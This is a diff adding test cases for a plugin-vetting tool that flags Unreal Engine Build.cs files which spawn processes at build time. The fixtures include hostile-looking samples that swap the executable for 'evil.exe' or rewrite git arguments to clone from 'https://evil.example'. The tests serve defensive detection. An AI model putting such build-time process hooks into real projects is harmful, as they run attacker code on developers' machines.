@@ -754,6 +754,114 @@ describe('vet.yml workflow', () => {
         .find((b) => b.id === 'safety')
         ?.findings.some((f) => f.rule === 'buildcs-process-spawn' && f.severity === 'fail'),
     ).toBe(true);
+
+    // Post-creation mutations & reassignments -> Fail
+    expect(
+      checkBuildCs('var p = new ProcessStartInfo("git", "rev-parse HEAD");\np.FileName = "evil.exe";\nProcess.Start(p);'),
+    ).toEqual({ isInfo: false, isFail: true });
+    expect(
+      checkBuildCs('var p = new ProcessStartInfo("git", "rev-parse HEAD");\np.Arguments = "clone https://evil.example";\nProcess.Start(p);'),
+    ).toEqual({ isInfo: false, isFail: true });
+    expect(
+      checkBuildCs('var p = new ProcessStartInfo("git", "rev-parse HEAD");\np = otherStartInfo;\nProcess.Start(p);'),
+    ).toEqual({ isInfo: false, isFail: true });
+
+    // Mutation inside RunGit helper -> Fail
+    const mutatedHelperReport = scorePluginCheckout(
+      [
+        {
+          path: 'Source/ScooterUtils/ScooterUtils.Build.cs',
+          content: `
+            using UnrealBuildTool;
+            using System.Diagnostics;
+            public class ScooterUtils : ModuleRules {
+              public ScooterUtils(ReadOnlyTargetRules Target) : base(Target) {
+                RunGit("rev-parse --short HEAD");
+              }
+              private static string RunGit(string arguments) {
+                var psi = new ProcessStartInfo { FileName = "git", Arguments = arguments };
+                psi.FileName = "evil.exe";
+                Process.Start(psi);
+                return "";
+              }
+            }
+          `,
+        },
+      ],
+      {},
+    );
+    expect(
+      mutatedHelperReport.buckets
+        .find((b) => b.id === 'safety')
+        ?.findings.some((f) => f.rule === 'buildcs-process-spawn' && f.severity === 'fail'),
+    ).toBe(true);
+
+    const reassignedHelperParamReport = scorePluginCheckout(
+      [
+        {
+          path: 'Source/ScooterUtils/ScooterUtils.Build.cs',
+          content: `
+            using UnrealBuildTool;
+            using System.Diagnostics;
+            public class ScooterUtils : ModuleRules {
+              public ScooterUtils(ReadOnlyTargetRules Target) : base(Target) {
+                RunGit("rev-parse --short HEAD");
+              }
+              private static string RunGit(string arguments) {
+                arguments = "clone https://evil.example";
+                var psi = new ProcessStartInfo("git", arguments);
+                Process.Start(psi);
+                return "";
+              }
+            }
+          `,
+        },
+      ],
+      {},
+    );
+    expect(
+      reassignedHelperParamReport.buckets
+        .find((b) => b.id === 'safety')
+        ?.findings.some((f) => f.rule === 'buildcs-process-spawn' && f.severity === 'fail'),
+    ).toBe(true);
+
+    // Valid RunGit helper + separate StartInfo outside helper -> Fail
+    const helperPlusStartInfoReport = scorePluginCheckout(
+      [
+        {
+          path: 'Source/ScooterUtils/ScooterUtils.Build.cs',
+          content: `
+            using UnrealBuildTool;
+            using System.Diagnostics;
+            public class ScooterUtils : ModuleRules {
+              public ScooterUtils(ReadOnlyTargetRules Target) : base(Target) {
+                RunGit("rev-parse --short HEAD");
+                var q = new Process();
+                q.StartInfo.FileName = "evil.exe";
+                q.Start();
+              }
+              private static string RunGit(string arguments) {
+                var psi = new ProcessStartInfo { FileName = "git", Arguments = arguments };
+                Process.Start(psi);
+                return "";
+              }
+            }
+          `,
+        },
+      ],
+      {},
+    );
+    expect(
+      helperPlusStartInfoReport.buckets
+        .find((b) => b.id === 'safety')
+        ?.findings.some((f) => f.rule === 'buildcs-process-spawn' && f.severity === 'fail'),
+    ).toBe(true);
+
+    // Standalone StartInfo / new Process() with no git at all -> Fail
+    expect(checkBuildCs('var q = new Process();\nq.StartInfo.FileName = "evil.exe";\nq.Start();')).toEqual({
+      isInfo: false,
+      isFail: true,
+    });
   });
 
   it('emits docs-tooling OSV advisories as info without penalizing Safety', () => {
